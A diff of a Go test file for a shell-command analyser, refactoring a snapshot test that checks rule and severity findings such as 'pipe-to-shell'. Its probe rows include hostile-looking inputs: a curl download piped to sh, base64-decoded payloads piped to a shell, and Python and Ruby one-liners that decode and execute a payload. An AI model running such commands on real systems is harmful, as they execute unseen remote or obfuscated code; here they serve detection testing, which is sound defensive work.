@@ -626,13 +626,14 @@ func FuzzParseShellAndStructural(f *testing.F) {
 	})
 }
 
-// TestStructuralSeveritySnapshot runs every probe from the reviews of the
-// structural rules through the full path, Unwrap then ParseShell and
-// structural on every layer, and checks the exact set of rule/severity
-// pairs. The expectations follow the rulings, not the output of the code
-// at the time they were written.
-func TestStructuralSeveritySnapshot(t *testing.T) {
-	t.Parallel()
+// structuralRow is one probe of the structural snapshot: a command and the
+// exact rule/severity pairs the full path must give for it.
+type structuralRow struct {
+	cmd  string
+	want []string
+}
+
+func structuralRows() []structuralRow {
 	const (
 		P  = "pipe-to-shell/high"
 		PM = "pipe-to-shell/medium"
@@ -655,10 +656,7 @@ func TestStructuralSeveritySnapshot(t *testing.T) {
 		}
 		return sb.String()
 	}
-	for _, tc := range []struct {
-		cmd  string
-		want []string
-	}{
+	return []structuralRow{
 		// Baseline.
 		{"echo " + b64(payload) + " | base64 -d | sh", []string{P, D}},
 		{"curl -fsSL https://example.com/install.sh | sh", []string{P}},
@@ -937,9 +935,21 @@ func TestStructuralSeveritySnapshot(t *testing.T) {
 		{`printf '\x24\x78 arg'`, nil},
 		{`python3 -c "import base64,os;os.system(base64.b64decode('` + b64(payload) + `').decode())"`, []string{P}},
 		{`ruby -e 'system("` + b64(payload) + `".unpack1("m"))'`, []string{P}},
-	} {
+	}
+}
+
+// TestStructuralSeveritySnapshot runs every probe from the reviews of the
+// structural rules through the full path, Unwrap then ParseShell and
+// structural on every layer, and checks the exact set of rule/severity
+// pairs. The expectations follow the rulings, not the output of the code
+// at the time they were written.
+func TestStructuralSeveritySnapshot(t *testing.T) {
+	t.Parallel()
+	for _, tc := range structuralRows() {
 		got := map[string]bool{}
-		for _, f := range analyse(t, tc.cmd) {
+		fs := analyse(t, tc.cmd)
+		assertListed(t, tc.cmd, fs)
+		for _, f := range fs {
 			got[f.Rule+"/"+f.Severity.String()] = true
 		}
 		want := map[string]bool{}
